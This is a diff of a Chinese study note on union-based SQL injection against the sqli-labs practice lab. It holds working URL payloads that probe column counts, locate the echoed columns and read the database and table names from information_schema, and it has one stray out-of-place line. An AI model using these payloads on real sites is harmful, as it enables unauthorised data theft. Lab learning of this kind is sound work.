@@ -18,14 +18,22 @@ tags: ["notes"]
 ## 2.开始注入！
 通过报错等等尝试得到闭合方式后，就可以开始注入了
 #### 1. 联合查询注入
-个人感觉最公式化的注入
+公式化注入
 以less1举例
 1. 先确定列数和回显位
 ```
 ?id=1' order by 3 --+   正常
 ?id=1' order by 4 --+   报错，说明只有3列
-?id=-1' union select 1,2,3 --+   页面出现 2 和 3，确定回显位
-?id=-1' union select 1,2,database() --+  得到
 ```
-
-#### 2. 
+为得到回显位，不能让原本的输出结果输出出来
+输入?id=-1
+```
+?id=-1' union select 1,2,3 --+   页面出现 2 和 3，确定回显位
+```
+2. 查库查表查列查数据
+我已启动
+使用union 进行联合查询
+```
+?id=-1' union select 1,2,database() --+  得到库名
+?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database() --+  得到表名
+```
